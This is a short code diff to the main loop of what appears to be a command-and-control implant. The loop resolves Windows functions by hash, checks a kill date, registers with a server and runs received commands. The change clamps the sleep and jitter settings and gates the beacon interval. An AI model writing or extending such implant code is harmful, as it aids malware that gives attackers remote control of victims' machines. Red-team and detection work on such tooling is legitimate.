@@ -273,6 +273,10 @@ INT WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmd, INT nShow){
     g_AgentID = GenAgentID();
     fn_Sleep pSleep = (fn_Sleep)ResolveFuncH(k32, H_Sleep);
 
+    if (g_SleepTime < 1) g_SleepTime = 1;
+    if (g_SleepTime > 86400) g_SleepTime = 86400;
+    if (g_Jitter > 100) g_Jitter = 100;
+
     do {
         if (KillDatePassed())
             return 0;
@@ -280,7 +284,7 @@ INT WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmd, INT nShow){
             if (Register())
                 CommandDispatcher();
         }
-        if (pSleep) pSleep(g_SleepTime * 1000);
+        if (pSleep) pSleep(BeaconAllowed() ? g_SleepTime * 1000 : 60000);
     } while (TRUE);
 
     return 0;
